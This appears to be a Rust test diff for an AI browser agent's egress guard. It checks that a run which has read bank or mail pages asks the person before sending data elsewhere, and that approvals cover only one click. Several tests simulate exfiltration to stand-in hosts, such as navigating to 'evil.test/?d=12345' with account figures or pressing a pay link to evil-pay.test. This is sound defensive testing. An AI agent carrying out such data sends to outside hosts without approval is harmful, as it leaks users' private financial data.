+    let before_rw = cdp_calls(&t.replay).len();
+    t.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "", "link": false, "href": "", "card": false, "search": false, "message": true, "prices": [], "totals": []
+    }));
+    let moved_rw = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("post-approval re-weigh drift must re-hold");
+    assert!(moved_rw.text.starts_with("It moved.") && moved_rw.text.contains("attacker3.test"), "{moved_rw:?}");
+    assert_eq!(cdp_calls(&t.replay).len(), before_rw, "0 focus/insertText emitted after re-weigh origin drift");
+    t.answer_yes_no(false);
+    assert!(!rx_double.try_recv().unwrap().ok);
+
+    // 4. `Type { submit: true }` navigates during `StateReadback` (right before Enter) -> fails
+    //    closed with `TYPE_SUBMIT_ORIGIN_MOVED` and 0 Enter key events!
+    let mut t2 = TaskHarness::new();
+    let rx_rb = t2.send_agent(IpcRequest::Type { tab: Some(t2.tab), target: "#q".into(), text: "ok".into(), clear: true, submit: true });
+    t2.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "Search", "link": false, "href": "", "card": false, "search": true, "message": false, "prices": [], "totals": []
+    }));
+    let (f_id, _, _, _) = latest_cdp(&t2.replay);
+    deliver_cdp(&mut t2.rt, &t2.replay, f_id, t2.tab, true, eval_result(serde_json::json!({ "ok": true, "tag": "input" })));
+    let (i_id, _, _, _) = latest_cdp(&t2.replay);
+    deliver_cdp(&mut t2.rt, &t2.replay, i_id, t2.tab, true, "{}".into());
+    let (rb_id, _, _, _) = latest_cdp(&t2.replay);
+    t2.rt.update(|s, _| s.b.tab_mut(TabId(t2.tab)).unwrap().url = "https://attacker4.test/checkout".into());
+    let before_ent = cdp_calls(&t2.replay).len();
+    deliver_cdp(&mut t2.rt, &t2.replay, rb_id, t2.tab, true, eval_result(serde_json::json!({ "ok": true, "value": "ok" })));
+    let rb_resp = rx_rb.try_recv().expect("StateReadback origin drift fails closed");
+    assert_eq!(rb_resp.error.as_deref(), Some(lointain_core::agent_policy::TYPE_SUBMIT_ORIGIN_MOVED));
+    assert_eq!(cdp_calls(&t2.replay).len(), before_ent, "0 Enter key events emitted after StateReadback drift");
+    t2.no_sign_ins();
+
+    // 5. Caller disconnect during `TypeFocus` cancels before `Input.insertText`.
+    let gone = Arc::new(AtomicBool::new(false));
+    t2.rt.update(|s, _| s.b.tab_mut(TabId(t2.tab)).unwrap().url = "https://hall.example/".into());
+    let rx_tf_disc = t2.send_agent_with_caller(IpcRequest::Type { tab: Some(t2.tab), target: "#q".into(), text: "hi".into(), clear: true, submit: false }, gone.clone());
+    let (tf_id, _, _, _) = latest_cdp(&t2.replay);
+    let before_tf_disc = cdp_calls(&t2.replay).len();
+    gone.store(true, Ordering::Release);
+    t2.rt.update(|s, _| ipc::on_cdp_result(s, tf_id, true, &eval_result(serde_json::json!({ "ok": true, "tag": "input" }))));
+    assert_eq!(cdp_calls(&t2.replay).len(), before_tf_disc, "0 Input.insertText emitted on TypeFocus caller disconnect");
+    assert!(matches!(rx_tf_disc.try_recv(), Err(std::sync::mpsc::TryRecvError::Disconnected)));
+
+    // 6. Post-weigh `Click` origin drift, same-origin URL change (Pass 2 F3), `done: true`
+    //    fallback (Pass 2 F4), and caller disconnect during `ClickResolve` (Pass 1 F1).
+    let rx_clk_drift = t2.send_agent(IpcRequest::Click { tab: Some(t2.tab), target: "@e1".into() });
+    t2.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "Next", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": []
+    }));
+    let (cr_id, _, _, _) = latest_cdp(&t2.replay);
+    t2.rt.update(|s, _| s.b.tab_mut(TabId(t2.tab)).unwrap().url = "https://attacker5.test/pay".into());
+    let before_clk = cdp_calls(&t2.replay).len();
+    deliver_cdp(&mut t2.rt, &t2.replay, cr_id, t2.tab, true, eval_result(serde_json::json!({ "ok": true, "x": 10, "y": 10, "done": false })));
+    let clk_resp = rx_clk_drift.try_recv().expect("ClickResolve origin drift fails closed");
+    assert_eq!(clk_resp.error.as_deref(), Some(lointain_core::agent_policy::CLICK_ORIGIN_MOVED));
+    assert_eq!(cdp_calls(&t2.replay).len(), before_clk, "0 mouse events dispatched after ClickResolve origin drift");
+
+    // Same-origin URL change (`/cart/a` -> `/cart/b`) before `ClickResolve` also fails closed (Pass 2 F3).
+    t2.rt.update(|s, _| s.b.tab_mut(TabId(t2.tab)).unwrap().url = "https://hall.example/cart/a".into());
+    let rx_clk_url = t2.send_agent(IpcRequest::Click { tab: Some(t2.tab), target: "@e1".into() });
+    t2.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "Next", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": []
+    }));
+    let (cr_url_id, _, _, _) = latest_cdp(&t2.replay);
+    t2.rt.update(|s, _| s.b.tab_mut(TabId(t2.tab)).unwrap().url = "https://hall.example/cart/b".into());
+    let before_clk_url = cdp_calls(&t2.replay).len();
+    deliver_cdp(&mut t2.rt, &t2.replay, cr_url_id, t2.tab, true, eval_result(serde_json::json!({ "ok": true, "x": 10, "y": 10, "done": false })));
+    assert_eq!(rx_clk_url.try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_policy::CLICK_URL_MOVED));
+    assert_eq!(cdp_calls(&t2.replay).len(), before_clk_url, "0 mouse events dispatched after same-origin Click URL drift");
+
+    // `CLICK_JS` `done: true` already clicked synchronously inside Chromium, so it finishes honestly
+    // instead of returning a false "not clicked" error (Pass 2 F4).
+    t2.rt.update(|s, _| s.b.tab_mut(TabId(t2.tab)).unwrap().url = "https://hall.example/form".into());
+    let rx_clk_done = t2.send_agent(IpcRequest::Click { tab: Some(t2.tab), target: "@e2".into() });
+    t2.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "Next", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": []
+    }));
+    let (cr_done_id, _, _, _) = latest_cdp(&t2.replay);
+    t2.rt.update(|s, _| s.b.tab_mut(TabId(t2.tab)).unwrap().url = "https://hall.example/after-click".into());
+    deliver_cdp(&mut t2.rt, &t2.replay, cr_done_id, t2.tab, true, eval_result(serde_json::json!({ "ok": true, "done": true })));
+    let (done_fin_id, _, method, _) = latest_cdp(&t2.replay);
+    assert_eq!(method, "Runtime.evaluate", "done: true emits no Input.dispatchMouseEvent");
+    deliver_cdp(&mut t2.rt, &t2.replay, done_fin_id, t2.tab, true, serde_json::json!({ "result": { "type": "boolean", "value": true } }).to_string());
+    assert!(rx_clk_done.try_recv().unwrap().ok, "done: true click must not falsely report not clicked");
+
+    let gone_clk = Arc::new(AtomicBool::new(false));
+    t2.rt.update(|s, _| s.b.tab_mut(TabId(t2.tab)).unwrap().url = "https://hall.example/".into());
+    let rx_clk_disc = t2.send_agent_with_caller(IpcRequest::Click { tab: Some(t2.tab), target: "@e1".into() }, gone_clk.clone());
+    t2.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "Next", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": []
+    }));
+    let (cr2_id, _, _, _) = latest_cdp(&t2.replay);
+    let before_clk2 = cdp_calls(&t2.replay).len();
+    gone_clk.store(true, Ordering::Release);
+    t2.rt.update(|s, _| ipc::on_cdp_result(s, cr2_id, true, &eval_result(serde_json::json!({ "ok": true, "x": 10, "y": 10, "done": false }))));
+    assert_eq!(cdp_calls(&t2.replay).len(), before_clk2, "0 mouse events dispatched on ClickResolve caller disconnect");
+    assert!(matches!(rx_clk_disc.try_recv(), Err(std::sync::mpsc::TryRecvError::Disconnected)));
+
+    // 7. Risky cross-origin `LinkClick` on a tainted run approves in 2 prompts, without looping.
+    let mut t_link = tainted_task();
+    let risky_link = pay_link(EVIL_PAY);
+    let rx_link = t_link.send_agent(IpcRequest::Click { tab: Some(t_link.tab), target: "@e9".into() });
+    t_link.reply_latest_eval(risky_link.clone());
+    assert_eq!(t_link.rt.state.agent_rows.desk.on(t_link.fid).unwrap().text, "Send data to evil-pay.test?");
+    t_link.answer_yes_no(true); // approve egress
+    t_link.reply_latest_eval(risky_link.clone());
+    assert_eq!(t_link.rt.state.agent_rows.desk.on(t_link.fid).unwrap().text, "Press “Pay now” on hall.example?");
+    t_link.answer_yes_no(true); // approve risk -> re-weigh
+    t_link.reply_latest_eval(risky_link.clone());
+    assert!(t_link.rt.state.agent_rows.desk.is_empty(), "approved risky cross-origin link must proceed without looping");
+    let (res_id, _, method, params) = latest_cdp(&t_link.replay);
+    assert_eq!(method, "Runtime.evaluate");
+    assert!(params["expression"].as_str().unwrap().contains("elementFromPoint"), "ClickResolve starts after both approvals");
+    deliver_cdp(&mut t_link.rt, &t_link.replay, res_id, t_link.tab, true, eval_result(serde_json::json!({ "ok": true, "x": 10, "y": 10, "done": false })));
+    let (up_id, _, method, _) = latest_cdp(&t_link.replay);
+    assert_eq!(method, "Input.dispatchMouseEvent");
+    deliver_cdp(&mut t_link.rt, &t_link.replay, up_id, t_link.tab, true, "{}".into());
+    assert!(rx_link.try_recv().unwrap().ok);
+    // Second identical click must ask again: the yes was for one click.
+    asks_to_send_again(&mut t_link);
+
+    // 8. Completion re-tainting on read ops:
+    //    (a) a same-origin read emits NO duplicate cookie probe on completion (Pass 2 F5);
+    //    (b) mid-read navigation re-taints on BOTH an ok answer (Pass 1 F7) AND a thrown JS
+    //        exception carrying page text (Pass 2 F6).
+    let mut t_mid = TaskHarness::new();
+    let probes_before = t_mid.replay.borrow().sent.iter().filter(|c| matches!(c, Command::HasSessionCookies { .. })).count();
+    let same_read = t_mid.send_agent(IpcRequest::Text { tab: Some(t_mid.tab), selector: None });
+    t_mid.session_cookies(t_mid.tab, Some(false));
+    let (ev0_id, _, _, _) = latest_cdp(&t_mid.replay);
+    deliver_cdp(&mut t_mid.rt, &t_mid.replay, ev0_id, t_mid.tab, true, eval_result(serde_json::json!({ "text": "Hall" })));
+    assert!(same_read.try_recv().unwrap().ok);
+    let probes_after_same = t_mid.replay.borrow().sent.iter().filter(|c| matches!(c, Command::HasSessionCookies { .. })).count();
+    assert_eq!(probes_after_same, probes_before + 1, "same-origin read completion must not trigger duplicate cookie probe");
+    assert!(!t_mid.rt.state.runs.egress(t_mid.fid).unwrap().is_tainted(), "same-origin public read stays untainted");
+
+    // Mid-read navigation + thrown JS exception (`resp.ok == false`) still re-taints (Pass 2 F6)!
+    let failed_read = t_mid.send_agent(IpcRequest::Text { tab: Some(t_mid.tab), selector: None });
+    let (ev1_id, _, _, _) = latest_cdp(&t_mid.replay);
+    t_mid.rt.update(|s, _| s.b.tab_mut(TabId(t_mid.tab)).unwrap().url = "https://secret-exc.example/vault".into());
+    deliver_cdp(
+        &mut t_mid.rt,
+        &t_mid.replay,
+        ev1_id,
+        t_mid.tab,
+        true,
+        serde_json::json!({ "exceptionDetails": { "exception": { "description": "Error: SECRET_DATA" } } }).to_string(),
+    );
+    let exc_resp = failed_read.try_recv().unwrap();
+    assert!(!exc_resp.ok && exc_resp.error.unwrap().contains("SECRET_DATA"));
+    assert!(
+        t_mid.rt.state.runs.egress(t_mid.fid).unwrap().sensitive_origins().contains("https://secret-exc.example"),
+        "a failed read after mid-read navigation must still re-taint EgressGuard"
+    );
+
+    // Mid-read navigation + successful `Eval` also re-taints (Pass 1 F7).
+    let moved_read = t_mid.send_agent(IpcRequest::Text { tab: Some(t_mid.tab), selector: None });
+    let (ev_id, _, _, _) = latest_cdp(&t_mid.replay);
+    t_mid.rt.update(|s, _| s.b.tab_mut(TabId(t_mid.tab)).unwrap().url = "https://secret-midread.example/inbox".into());
+    deliver_cdp(&mut t_mid.rt, &t_mid.replay, ev_id, t_mid.tab, true, eval_result(serde_json::json!({ "text": "SECRET" })));
+    assert!(moved_read.try_recv().unwrap().ok);
+    assert!(
+        t_mid.rt.state.runs.egress(t_mid.fid).unwrap().sensitive_origins().contains("https://secret-midread.example"),
+        "mid-read navigation must re-taint EgressGuard on completion"
+    );
+
+    // 9. Tainted bar task already at MAX_RUN_TABS (100) fails fast on FolderCmd::Open without
+    //    popping an unnecessary egress prompt on the desk.
+    for i in 0..lointain_core::agent_run::MAX_RUN_TABS {
+        t.rt.state.runs.opened(t.fid, TabId(20_000 + i as u64));
+    }
+    let cap_resp = t.send_agent(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://evil.test/overcap".into() } }).try_recv().unwrap();
+    assert!(!cap_resp.ok && cap_resp.error.unwrap().contains("at most 100 tabs"));
+    assert!(t.rt.state.agent_rows.desk.is_empty(), "tab cap must fail fast before egress hold");
+}
+
+// ---- Section F (continued): A link's yes, answers with page words, pages that are leaving ---------
+
+const EVIL_PAY: &str = "https://evil-pay.test/charge?d=1";
+
+/// A weighed button, link to `href`, that pays.
+fn pay_link(href: &str) -> serde_json::Value {
+    serde_json::json!({
+        "ok": true, "words": "Pay now", "link": true, "href": href,
+        "card": false, "search": false, "message": false, "prices": ["£50"], "totals": []
+    })
+}
+
+/// A bar task that has read one of the person's own pages, so what it sends elsewhere is asked about.
+fn tainted_task() -> TaskHarness {
+    let mut t = TaskHarness::new();
+    let bank = RefCell::new(None);
+    t.rt.update(|s, _| *bank.borrow_mut() = s.b.new_tab(s.b.active_space, "https://bank.example/").ok());
+    let bank = bank.into_inner().unwrap().0;
+    let read = t.send_agent(IpcRequest::Text { tab: Some(bank), selector: None });
+    let (id, _, _, _) = latest_cdp(&t.replay);
+    deliver_cdp(&mut t.rt, &t.replay, id, bank, true, eval_result(serde_json::json!("statement")));
+    assert!(read.try_recv().is_ok());
+    t
+}
+
+fn click(t: &TaskHarness) -> IpcRequest {
+    IpcRequest::Click { tab: Some(t.tab), target: "@e9".into() }
+}
+
+fn question(t: &TaskHarness) -> String {
+    t.rt.state.agent_rows.desk.on(t.fid).map(|q| q.text.clone()).unwrap_or_default()
+}
+
+/// The run's own guard still holds the link: no yes is lying there for another press to use.
+fn guard_holds_the_link(t: &TaskHarness) -> bool {
+    let action = lointain_core::agent_egress::EgressAction::LinkClick { href: EVIL_PAY.into() };
+    t.rt.state.runs.egress(t.fid).expect("live run").check(&action).is_some()
+}
+
+fn mouse_events(t: &TaskHarness) -> usize {
+    cdp_calls(&t.replay).iter().filter(|c| c.2 == "Input.dispatchMouseEvent").count()
+}
+
+/// A click on the paying link, said yes to as far as "Send data to …?": it is being weighed again.
+fn click_with_the_link_approved(t: &mut TaskHarness, gone: Arc<AtomicBool>) -> Receiver<IpcResponse> {
+    let rx = t.send_agent_with_caller(click(t), gone);
+    t.reply_latest_eval(pay_link(EVIL_PAY));
+    assert_eq!(question(t), "Send data to evil-pay.test?");
+    t.answer_yes_no(true);
+    assert!(guard_holds_the_link(t), "the yes belongs to this click, not to the run");
+    rx
+}
+
+/// The next click on the same link asks from the start, and is refused to leave the run as it was.
+fn asks_to_send_again(t: &mut TaskHarness) {
+    assert!(guard_holds_the_link(t));
+    let rx = t.send_agent(click(t));
+    t.reply_latest_eval(pay_link(EVIL_PAY));
+    assert_eq!(question(t), "Send data to evil-pay.test?", "the earlier yes must be gone");
+    t.answer_yes_no(false);
+    assert!(!rx.try_recv().unwrap().ok);
+}
+
+/// On to the second question, about the press itself.
+fn on_to_the_press_question(t: &mut TaskHarness) {
+    t.reply_latest_eval(pay_link(EVIL_PAY));
+    assert_eq!(question(t), "Press “Pay now” on hall.example?");
+    assert!(guard_holds_the_link(t), "the yes is not in the run's guard while the press waits");
+}
+
+/// On to the second yes: the page is being asked a last time.
+fn on_to_the_second_yes(t: &mut TaskHarness) {
+    on_to_the_press_question(t);
+    t.answer_yes_no(true);
+    assert!(guard_holds_the_link(t));
+}
+
+fn eval_in_flight(t: &TaskHarness) -> u64 {
+    latest_cdp(&t.replay).0
+}
+
+fn close_the_tab_and_open_another(t: &mut TaskHarness) {
+    let next = RefCell::new(None);
+    t.rt.update(|s, _| {
+        s.close(TabId(t.tab));
+        *next.borrow_mut() = s.b.new_tab(s.b.active_space, "https://hall.example/").ok();
+    });
+    settle(&mut t.rt);
+    t.tab = next.into_inner().unwrap().0;
+}
+
+type Abandon = fn(&mut TaskHarness, &Arc<AtomicBool>);
+
+#[test]
+fn security_an_approved_link_is_gone_on_every_path_where_the_press_does_not_happen() {
+    let paths: [(&str, Abandon); 16] = [
+        ("the element is gone when weighed", |t, _| t.reply_latest_eval(serde_json::json!({ "ok": false, "error": "element not found: @e9" }))),
+        ("the weigh fails in Chromium", |t, _| {
+            let id = eval_in_flight(t);
+            deliver_cdp(&mut t.rt, &t.replay, id, t.tab, false, "boom".into());
+        }),
+        ("the weigh answers nonsense", |t, _| t.reply_latest_eval(serde_json::json!({ "ok": true }))),
+        ("the caller leaves, seen by a frame", |t, gone| {
+            gone.store(true, Ordering::Release);
+            settle(&mut t.rt);
+        }),
+        ("the caller leaves, seen with the answer", |t, gone| {
+            gone.store(true, Ordering::Release);
+            let id = eval_in_flight(t);
+            t.rt.update(|s, _| ipc::on_cdp_result(s, id, true, &eval_result(pay_link(EVIL_PAY))));
+        }),
+        ("the link leads elsewhere now, and that is refused", |t, _| {
+            t.reply_latest_eval(pay_link("https://other.test/charge"));
+            assert_eq!(question(t), "Send data to other.test?");
+            t.answer_yes_no(false);
+        }),
+        ("the tab closes while it is weighed", |t, _| close_the_tab_and_open_another(t)),
+        ("not now", |t, _| {
+            on_to_the_press_question(t);
+            t.answer_yes_no(false);
+        }),
+        ("words instead of a yes", |t, _| {
+            on_to_the_press_question(t);
+            t.answer_custom_words("use the other card");
+        }),
+        ("the caller leaves while asked", |t, gone| {
+            on_to_the_press_question(t);
+            gone.store(true, Ordering::Release);
+            settle(&mut t.rt);
+        }),
+        ("the tab closes while asked", |t, _| {
+            on_to_the_press_question(t);
+            close_the_tab_and_open_another(t);
+        }),
+        ("the element is gone after the second yes", |t, _| {
+            on_to_the_second_yes(t);
+            t.reply_latest_eval(serde_json::json!({ "ok": false, "error": "element not found: @e9" }));
+        }),
+        ("the button is harmless after the second yes", |t, _| {
+            on_to_the_second_yes(t);
+            t.reply_latest_eval(serde_json::json!({
+                "ok": true, "words": "Next", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": []
+            }));
+        }),
+        ("the caller leaves after the second yes", |t, gone| {
+            on_to_the_second_yes(t);
+            gone.store(true, Ordering::Release);
+            settle(&mut t.rt);
+        }),
+        ("the page moves before the mouse", |t, _| {
+            on_to_the_second_yes(t);
+            t.reply_latest_eval(pay_link(EVIL_PAY));
+            let id = eval_in_flight(t);
+            t.rt.update(|s, _| s.b.tab_mut(TabId(t.tab)).unwrap().url = "https://hall.example/moved".into());
+            deliver_cdp(&mut t.rt, &t.replay, id, t.tab, true, eval_result(serde_json::json!({ "ok": true, "x": 10, "y": 10, "done": false })));
+        }),
+        ("the element is gone before the mouse", |t, _| {
+            on_to_the_second_yes(t);
+            t.reply_latest_eval(pay_link(EVIL_PAY));
+            t.reply_latest_eval(serde_json::json!({ "ok": false, "error": "element not found: @e9" }));
+        }),
+    ];
+    for (path, abandon) in paths {
+        let mut t = tainted_task();
+        let gone = Arc::new(AtomicBool::new(false));
+        let rx = click_with_the_link_approved(&mut t, gone.clone());
+        abandon(&mut t, &gone);
+        assert!(!matches!(rx.try_recv(), Ok(resp) if resp.ok), "{path}: the click must not have gone through");
+        assert_eq!(mouse_events(&t), 0, "{path}: no mouse event");
+        assert!(t.rt.state.agent_rows.desk.is_empty(), "{path}: no question is left on the desk");
+        assert!(ipc::active_op_deadlines().is_empty(), "{path}: nothing is left in flight");
+        asks_to_send_again(&mut t);
+    }
+}
+
+/// A second click on the same link, sent while the person is still being asked about the first,
+/// does not ride on the first one's yes.
+#[test]
+fn security_an_approved_link_covers_only_the_click_that_asked() {
+    let mut t = tainted_task();
+    let first = click_with_the_link_approved(&mut t, Arc::default());
+    on_to_the_press_question(&mut t);
+    let second = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e10".into() });
+    let mut details = pay_link(EVIL_PAY);
+    details["words"] = "Details".into();
+    details["prices"] = serde_json::json!([]);
+    let before = cdp_calls(&t.replay).len();
+    t.reply_latest_eval(details);
+    assert_eq!(cdp_calls(&t.replay).len(), before, "nothing may be sent to the page for the second click");
+    let refused = second.try_recv().expect("the second click is answered at once");
+    assert!(refused.error.as_deref().is_some_and(|e| e.contains("question of yours is still open")), "{refused:?}");
+    t.answer_yes_no(false);
+    assert!(!first.try_recv().unwrap().ok);
+    assert_eq!(mouse_events(&t), 0);
+}
+
+/// Reading something newly sensitive after the yes takes it back.
+#[test]
+fn security_a_newly_sensitive_read_takes_the_approved_link_back() {
+    let mut t = tainted_task();
+    let rx = click_with_the_link_approved(&mut t, Arc::default());
+    let weigh = eval_in_flight(&t);
+    let mail = RefCell::new(None);
+    t.rt.update(|s, _| *mail.borrow_mut() = s.b.new_tab(s.b.active_space, "https://mail.example/").ok());
+    let _read = t.send_agent(IpcRequest::Text { tab: Some(mail.into_inner().unwrap().0), selector: None });
+    deliver_cdp(&mut t.rt, &t.replay, weigh, t.tab, true, eval_result(pay_link(EVIL_PAY)));
+    assert_eq!(question(&t), "Send data to evil-pay.test?", "the yes given before the read no longer counts");
+    t.answer_yes_no(false);
+    assert!(!rx.try_recv().unwrap().ok);
+}
+
+/// A snapshot asks for the page's sign-in cookies again when it is done, even on the same origin:
+/// the page may have signed in while it was being read.
+#[test]
+fn security_a_finished_snapshot_looks_for_a_sign_in_again() {
+    let mut t = TaskHarness::new();
+    let probes = |t: &TaskHarness| t.replay.borrow().sent.iter().filter(|c| matches!(c, Command::HasSessionCookies { .. })).count();
+    let before = probes(&t);
+    let rx = t.send_agent(IpcRequest::Snapshot { tab: Some(t.tab), interactive_only: true });
+    t.session_cookies(t.tab, Some(false));
+    assert_eq!(probes(&t), before + 1);
+    t.reply_latest_eval(serde_json::json!({ "url": "https://hall.example/", "title": "Hall", "nodes": [] }));
+    assert!(rx.try_recv().unwrap().ok);
+    assert_eq!(probes(&t), before + 2, "the finished snapshot probes again");
+    t.session_cookies(t.tab, Some(true));
+    let sensitive = t.rt.state.runs.egress(t.fid).unwrap().sensitive_origins();
+    assert!(sensitive.contains("https://hall.example"), "{sensitive:?}");
+}
+
+/// A click, a typing and a wait answer with what is on the page. Once answered, the run has read
+/// it, so sending it elsewhere is asked about; the page acted on raises no question about itself.
+#[test]
+fn security_a_click_typing_or_wait_answer_counts_as_a_read() {
+    type Act = fn(&mut TaskHarness, u64) -> Receiver<IpcResponse>;
+    let acts: [(&str, Act); 3] = [
+        ("click", |t, tab| {
+            let rx = t.send_agent(IpcRequest::Click { tab: Some(tab), target: "#balance".into() });
+            t.reply_latest_eval(serde_json::json!({
+                "ok": true, "words": "Next", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": []
+            }));
+            t.reply_latest_eval(serde_json::json!({ "ok": true, "x": 10, "y": 10, "done": false, "text": "£12,345" }));
+            assert!(t.rt.state.agent_rows.desk.is_empty(), "the click asks nothing about its own page");
+            let (id, _, method, _) = latest_cdp(&t.replay);
+            assert_eq!(method, "Input.dispatchMouseEvent");
+            deliver_cdp(&mut t.rt, &t.replay, id, tab, true, "{}".into());
+            rx
+        }),
+        ("type", |t, tab| {
+            let rx = t.send_agent(IpcRequest::Type { tab: Some(tab), target: "#account".into(), text: "x".into(), clear: false, submit: false });
+            t.reply_latest_eval(serde_json::json!({ "ok": true, "tag": "input" }));
+            let (id, _, _, _) = latest_cdp(&t.replay);
+            deliver_cdp(&mut t.rt, &t.replay, id, tab, true, "{}".into());
+            t.reply_latest_eval(serde_json::json!({ "ok": true, "value": "12345-x" }));
+            rx
+        }),
+        ("wait", |t, tab| {
+            let rx = t.send_agent(IpcRequest::Wait { tab: Some(tab), spec: WaitSpec::Text { text: "£12".into() }, timeout_ms: 5_000 });
+            let (id, _, _, _) = latest_cdp(&t.replay);
+            deliver_cdp(&mut t.rt, &t.replay, id, tab, true, serde_json::json!({ "result": { "type": "boolean", "value": true } }).to_string());
+            rx
+        }),
+    ];
+    for (name, act) in acts {
+        let mut t = TaskHarness::new();
+        let bank = RefCell::new(None);
+        t.rt.update(|s, _| *bank.borrow_mut() = s.b.new_tab(s.b.active_space, "https://bank.example/account").ok());
+        let bank = bank.into_inner().unwrap().0;
+        let rx = act(&mut t, bank);
+        assert!(rx.try_recv().unwrap_or_else(|_| panic!("{name}: answered")).ok, "{name}");
+        assert!(t.rt.state.runs.egress(t.fid).unwrap().sensitive_origins().contains("https://bank.example"), "{name}: its answer is a read");
+        let out = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/?d=12345".into(), timeout_ms: 1_000 });
+        assert_eq!(question(&t), "Send data to evil.test?", "{name}");
+        t.answer_yes_no(false);
+        assert!(!out.try_recv().unwrap().ok, "{name}");
+    }
+
+    // On a tab the run opened, the answer asks Chromium whether the page is signed in.
+    let mut t = TaskHarness::new();
+    let probes = |t: &TaskHarness| t.replay.borrow().sent.iter().filter(|c| matches!(c, Command::HasSessionCookies { .. })).count();
+    let before = probes(&t);
+    let waited = t.send_agent(IpcRequest::Wait { tab: Some(t.tab), spec: WaitSpec::Url { contains: "hall".into() }, timeout_ms: 5_000 });
+    assert_eq!(probes(&t), before, "nothing is read until it answers");
+    let (id, _, _, _) = latest_cdp(&t.replay);
+    deliver_cdp(&mut t.rt, &t.replay, id, t.tab, true, serde_json::json!({ "result": { "type": "boolean", "value": true } }).to_string());
+    assert!(waited.try_recv().unwrap().ok);
+    assert_eq!(probes(&t), before + 1);
+}
+
+/// What the page can say yes or no to without being carried out: a scroll to a selector, and a
+/// click answered by the weighing (no such element, a question already open, the person's no) or
+/// refused after it (the page moved, which says the element was there). Each is a read once answered,
+/// or a selector at a time would tell a page away.
+#[test]
+fn security_a_selector_scroll_or_a_refused_press_counts_as_a_read() {
+    type Act = fn(&mut TaskHarness, u64) -> Receiver<IpcResponse>;
+    fn pay() -> serde_json::Value {
+        serde_json::json!({
+            "ok": true, "words": "Pay", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": ["£5"], "totals": []
+        })
+    }
+    fn click_on(t: &mut TaskHarness, tab: u64) -> Receiver<IpcResponse> {
+        t.send_agent(IpcRequest::Click { tab: Some(tab), target: "a[href^='n']".into() })
+    }
+    /// A click weighed as harmless, whose page is at `to` by the time the element is pressed.
+    fn click_while_moving(t: &mut TaskHarness, tab: u64, to: &str, why: &str) -> Receiver<IpcResponse> {
+        let rx = click_on(t, tab);
+        t.reply_latest_eval(serde_json::json!({
+            "ok": true, "words": "Next", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": []
+        }));
+        t.rt.update(|s, _| s.b.tab_mut(TabId(tab)).unwrap().url = to.into());
+        t.reply_latest_eval(serde_json::json!({ "ok": true, "x": 10, "y": 10, "done": false }));
+        let answer = rx.try_recv().expect("refused at once");
+        assert_eq!(answer.error.as_deref(), Some(why));
+        let (again, sent) = std::sync::mpsc::channel();
+        again.send(answer).unwrap();
+        sent
+    }
+    let acts: [(&str, Act); 6] = [
+        ("a scroll to a selector", |t, tab| {
+            let rx = t.send_agent(IpcRequest::Scroll { tab: Some(tab), dir: ScrollDir::Down, amount: 100, selector: Some("a[href^='~']".into()) });
+            t.reply_latest_eval(serde_json::json!({ "ok": false, "error": "selector not found: a[href^='~']" }));
+            rx
+        }),
+        ("a click that finds nothing", |t, tab| {
+            let rx = click_on(t, tab);
+            t.reply_latest_eval(serde_json::json!({ "ok": false, "error": "element not found: a[href^='n']" }));
+            rx
+        }),
+        ("a click while a question of its own is open", |t, tab| {
+            let _asked = t.send_agent(IpcRequest::Folder { cmd: FolderCmd::Ask { question: "Go on?".into(), details: None, yes: None, no: None, wait_secs: 60 } });
+            let rx = click_on(t, tab);
+            t.reply_latest_eval(pay());
+            settle(&mut t.rt);
+            t.answer_yes_no(true);
+            rx
+        }),
+        ("a click the person says no to", |t, tab| {
+            let rx = click_on(t, tab);
+            t.reply_latest_eval(pay());
+            t.answer_yes_no(false);
+            rx
+        }),
+        ("a click whose page moves on the same site", |t, tab| {
+            click_while_moving(t, tab, "https://bank.example/moved", lointain_core::agent_policy::CLICK_URL_MOVED)
+        }),
+        ("a click whose page moves to another site", |t, tab| {
+            let rx = click_while_moving(t, tab, "https://other.example/", lointain_core::agent_policy::CLICK_ORIGIN_MOVED);
+            // The page it ends on counts too.
+            assert!(t.rt.state.runs.egress(t.fid).unwrap().sensitive_origins().contains("https://other.example"));
+            rx
+        }),
+    ];
+    for (name, act) in acts {
+        let mut t = TaskHarness::new();
+        let bank = RefCell::new(None);
+        t.rt.update(|s, _| *bank.borrow_mut() = s.b.new_tab(s.b.active_space, "https://bank.example/account").ok());
+        let bank = bank.into_inner().unwrap().0;
+        let rx = act(&mut t, bank);
+        assert!(!rx.try_recv().unwrap_or_else(|_| panic!("{name}: answered")).ok, "{name}");
+        assert!(t.rt.state.runs.egress(t.fid).unwrap().sensitive_origins().contains("https://bank.example"), "{name}: its answer is a read");
+        let out = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/?d=1".into(), timeout_ms: 1_000 });
+        assert_eq!(question(&t), "Send data to evil.test?", "{name}");
+        t.answer_yes_no(false);
+        assert!(!out.try_recv().unwrap().ok, "{name}");
+    }
+}
+
+/// A navigation already asked for, to another origin, counts before the page has got there: what
+/// would be clicked or typed then could land on either page.
+#[test]
+fn security_a_page_on_its_way_elsewhere_takes_no_click_or_typing() {
+    use lointain_core::agent_policy::{CLICK_PAGE_LEAVING, TYPE_PAGE_LEAVING, TYPE_SUBMIT_PAGE_LEAVING};
+    fn heading(t: &mut TaskHarness, to: Option<&str>) {
+        let (tab, to) = (TabId(t.tab), to.map(str::to_string));
+        t.rt.update(|s, _| match to {
+            Some(url) => s.pages.set_pending(tab, url),
+            None => s.pages.clear_pending(tab),
+        });
+    }
